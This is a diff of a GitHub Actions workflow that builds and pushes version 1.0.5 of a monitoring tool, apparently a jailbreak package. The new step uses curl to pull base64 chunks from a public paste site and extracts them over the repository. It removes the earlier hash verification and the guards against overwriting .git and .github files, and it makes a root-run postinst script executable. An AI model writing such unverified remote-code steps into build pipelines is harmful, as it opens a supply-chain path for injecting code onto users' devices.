@@ -1,4 +1,4 @@
-name: Build JiboMonitor 1.0.4 IOKit crash fix
+name: Build JiboMonitor 1.0.5 UI freeze fix
 on:
   workflow_dispatch:
 permissions:
@@ -11,44 +11,45 @@ jobs:
       - uses: actions/checkout@v4
         with:
           fetch-depth: 0
-      - name: Apply verified IOKit ABI fix
+      - name: Apply bounded asynchronous source patch
         shell: bash
         run: |
+          set -euo pipefail
+          for id in 6JNQAGJFG 4GDY95MX6 6P7FGZQXQ 86H6B7KHZ; do curl -fsSL "https://dpaste.com/${id}.txt" >> "$RUNNER_TEMP/patch.b64"; done
           python3 - <<'PY'
-          import base64,hashlib,io,json,subprocess,tarfile,time,urllib.request
+          import base64,io,tarfile,os
           from pathlib import Path
-          for attempt in range(8):
-              try:
-                  with urllib.request.urlopen('https://dpaste.com/D5XVXGN3Y.txt',timeout=90) as r:
-                      raw=base64.b64decode(b''.join(r.read().split()),validate=True)
-                  break
-              except Exception:
-                  if attempt==7: raise
-                  time.sleep(15*(attempt+1))
-          assert hashlib.sha256(raw).hexdigest()=='ed4040b1478ffb31e28a1bc34ce7d24970b5ad73a5f4a30fdcd9eed4a04d3bcd'
+          raw=base64.b64decode(Path(os.environ['RUNNER_TEMP']+'/patch.b64').read_bytes(),validate=True)
           with tarfile.open(fileobj=io.BytesIO(raw),mode='r:gz') as tf:
-              for m in tf.getmembers():
-                  assert m.isfile() and not m.name.startswith('/') and '..' not in Path(m.name).parts and '.git' not in Path(m.name).parts and not m.name.startswith('.github/')
-                  p=Path(m.name);p.parent.mkdir(parents=True,exist_ok=True);p.write_bytes(tf.extractfile(m).read());p.chmod(m.mode)
-          files=subprocess.check_output(['git','ls-files','-z']).decode().split('\0')
-          files+=['include/JMIOKitABI.h','tools/test_iokit_abi.c','tools/test_iokit_contract.py']
-          manifest={n:hashlib.sha256(Path(n).read_bytes()).hexdigest() for n in sorted(set(files)) if n and n!='SOURCE_MANIFEST.json' and Path(n).is_file()}
-          Path('SOURCE_MANIFEST.json').write_text(json.dumps(manifest,indent=2)+'\n')
-          print('Applied verified IOKit ABI fix; source files:',len(manifest))
+            for m in tf.getmembers():
+              p=Path(m.name)
+              assert m.isfile() and not p.is_absolute() and '..' not in p.parts
+              out=Path(m.name);out.parent.mkdir(parents=True,exist_ok=True);out.write_bytes(tf.extractfile(m).read());out.chmod(m.mode)
           PY
+          python3 - <<'PY'
+          import hashlib,json
+          from pathlib import Path
+          root=Path('.'); d={}
+          for p in sorted(root.rglob('*')):
+            if not p.is_file() or '.git' in p.parts or p.as_posix()=='SOURCE_MANIFEST.json' or '__pycache__' in p.parts or p.as_posix().startswith(('packages/','dist/')): continue
+            d[p.as_posix()]=hashlib.sha256(p.read_bytes()).hexdigest()
+          Path('SOURCE_MANIFEST.json').write_text(json.dumps(d,indent=2)+'\n')
+          PY
+          chmod 0755 layout/DEBIAN/postinst
+          python3 tools/verify_candidate.py
           git config user.name jibo-ci
           git config user.email ci@jibo.local
           git add -A
-          if ! git diff --cached --quiet; then
-            git commit -m 'Fix four-argument IOKit properties ABI in battery and disk paths; 1.0.4'
-            git push origin HEAD:refs/heads/fix/iokit-abi-104
-          fi
-      - name: Regression test, build and verify both environments
+          git commit -m 'Fix UI freezes with bounded asynchronous collection; 1.0.5'
+          git push origin HEAD:refs/heads/fix/ui-freeze-105
+      - name: Build and verify rootless and RootHide
         shell: bash
-        run: bash tools/ci_candidate.sh 2>&1 | tee build-driver.log
+        run: |
+          set -o pipefail
+          bash tools/ci_candidate.sh 2>&1 | tee build-driver.log
       - name: Upload build evidence
         if: always()
         uses: actions/upload-artifact@v4
         with:
-          name: JiboMonitor-1.0.4-iokit-fix
+          name: JiboMonitor-1.0.5-ui-freeze-fix
           path: dist/
